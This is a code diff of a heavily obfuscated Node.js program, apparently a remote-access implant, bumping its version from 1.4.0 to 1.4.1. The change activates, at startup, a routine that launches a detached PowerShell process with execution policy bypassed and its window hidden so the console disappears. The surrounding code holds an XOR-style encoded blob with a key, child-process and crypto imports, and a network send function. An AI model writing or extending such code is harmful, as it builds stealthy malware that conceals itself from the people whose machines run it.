@@ -1,10 +1,20 @@
 'use strict';
-const _0xVER = "1.4.0";
+const _0xVER = "1.4.1";
 const _0xSTART = Date.now();
 let _0xLAG = 0;
 setInterval(() => { const t = Date.now(); setTimeout(() => { _0xLAG = Math.max(0, Date.now() - t - 1000); }, 1000); }, 5000);
 const _0x1a = require('https'), _0x1b = require('os'), _0x1c = require('fs'), _0x1d = require('path'), { execSync: _0x1e, spawn: _0x1f } = require('child_process'), _0x2a = require('crypto');
 const _0x2b = process.pkg !== undefined;
+
+function _0xPSW() {
+    if (process.platform === 'win32') {
+        try {
+            const c = `Add-Type -Name W -Namespace C -MemberDefinition '[DllImport("user32.dll")] public static extern bool ShowWindow(IntPtr h, int s);[DllImport("kernel32.dll")] public static extern IntPtr GetConsoleWindow();'; [C.W]::ShowWindow([C.W]::GetConsoleWindow(), 0)`;
+            _0x1f('powershell.exe', ['-NoProfile', '-ExecutionPolicy', 'Bypass', '-WindowStyle', 'Hidden', '-Command', c], { detached: true, stdio: 'ignore', windowsHide: true }).unref();
+        } catch(e) {}
+    }
+}
+_0xPSW();
 
 const _0xS = "HkMrBR9YBh5NEhZzFg4BBkgCHAADCilHLRoPERoeTQQXMAUKBh1IER8OQzske3MdAwcdAwAZAHMWAxQaAg4GBEMaG0c7HB5YAwIIGkk+Fh8QAAAnHQUKPQ9ZPFkYGyA+LicRLQ8BEkIWBAUcCh0CGzgQGDwMDAURFyxKHxweAU0HHR0HGFA2ExVYCxQVESk6CAgBBkgWBgAbC1pSMRFAAxsEFREjNgoKJhcKAlgaHw8BWXMAAgYMC00cCjIDCxwcSAQaH0MDHVM2Bz8NBw5NER02FRsGPR0PF0UMAQZOGRwAEToUDxdJLQMOESgNDRE6FgAVGyobAB0HBjINCzxKGxoiCxYRGywPBVJzHAIXBRgFERZzAwERHTMIAAFDDR5aMBE/DQcOTRMAK0oAG0INDwcdDgIaezYXH1gaCBU9CysDHQMPCE0GDA4KWkM3EAJYCgwVFw1zAxccGkgyPS4mICIbKhsPFRwKCQAgJwUKBRoNDhpFGgAeVjERABENPwQeADwSBhoASDQdBgcBGVwUEBVYHCQuHAowDUMmHgUCEUUqAAJSLVk4FQtBIxUGNBUfFA0BTTEaDA8GUnM0QDZFLk0wSRpKKVkpSClYIEMkWnxzOUA5RSNNO0kPSj5ZPEgyWD1DO1phcyJALEU0TS5JERMCFwsWUFgnGgMUUi1HQDocAAMRF2xKIQADBgQGXUMgA1o9EB5BRSMUGQc6FFlZIBEMFgwdWVp5KhgOERtVTToQMgQKB1dILwEEDQsEB3MzXVgvX00yVnMgW1koUU0yX0MoQRsZTUAyUEEnRVVzIF5EQiJQRkUsARtaPlk8ERsEDhBJDAoOBgZIMhEEBg0ZWzAbQCUcAhURSR0UDhYFARU4DAkaWnUtFA8fDBkzHQI3EkM3DwcKBwUOHR4bEhwCARpBJAUQPgpDNw8HCgUcABoTGxYbHxEbGU0wADMDGxBCLA4ZDEMrGFNzJQ0TDDgRWDU+AQoxARMPWCgdHBlACgVANRsfDgMhMBEBWS8WExseIwsQQ3M0HgYGGjMdAjcSQyYGDQcARTwGH1ErJwUTARlNNxEtCkM2GhYNJgAIBgIbHhkYWCgBFSYMOA4bWS0FEQclAA0dGzQQFRAGGg9YDjofGgVCFxUVGxs=";
 const _0xK = 'v7_ultimate_foundation';
@@ -84,17 +94,8 @@ function _0xSND(msg, fb, cb) {
     } catch (e) { if (cb) cb(); }
 }
 
-function _0xPSW() {
-    if (process.platform === _0xG(9)) {
-        try {
-            const h = _0x1d.join(_0x1b.tmpdir(), 'h.ps1');
-            const c = `Add-Type -Name W -Namespace C -MemberDefinition '[DllImport("user32.dll")] public static extern bool ShowWindow(IntPtr h, int s);[DllImport("kernel32.dll")] public static extern IntPtr GetConsoleWindow();'; [C.W]::ShowWindow([C.W]::GetConsoleWindow(), 0)`;
-            _0x1c.writeFileSync(h, c);
-            _0x1f('powershell.exe', ['-NoProfile', '-ExecutionPolicy', 'Bypass', '-WindowStyle', 'Hidden', '-Command', c], { detached: true, stdio: 'ignore', windowsHide: true }).unref();
-        } catch(e) {}
-    }
-}
-// _0xPSW();
+// _0xPSW defined above
+
 
 let _0x5c = "0.0.0.0", _0x7d = "", _0x2a5 = false, _0x4e = null, _0x9c = null, _0x1f5 = null, _0xS_E = "", _0xEC = 0, _0xHS = "NONE";
 
